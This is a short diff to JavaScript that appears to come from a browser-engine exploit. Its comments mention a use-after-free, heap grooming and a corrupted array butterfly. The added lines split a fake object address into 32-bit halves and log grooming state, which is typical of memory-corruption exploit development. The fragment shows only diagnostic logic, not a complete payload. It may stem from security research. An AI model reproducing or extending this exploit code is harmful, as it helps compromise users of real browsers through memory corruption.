@@ -917,6 +917,10 @@ function loadHistoryCritical() {
     // 65536 == uncorrupted outerGraph length; UAF fires when length >> 0x10000.
 
     if (result[1] === result[DUPLICATE_INDEX]) {
+      const fakeHigh = Math.floor(fakeAddress / 0x100000000);
+      const fakeLow32 = fakeAddress - fakeHigh * 0x100000000;
+      const ctrl = result[CONTROL_INDEX]; // -64000 means butterfly covers idx 65535
+      emit("GROOM-EXPECT", `fake-low32=${fakeLow32}-fake=${hex(fakeAddress)}-ctrl=${ctrl}-arrlen=${compositionLength}`);
       result[DUPLICATE_INDEX] = undefined;
       candidate = null;
       result = null;
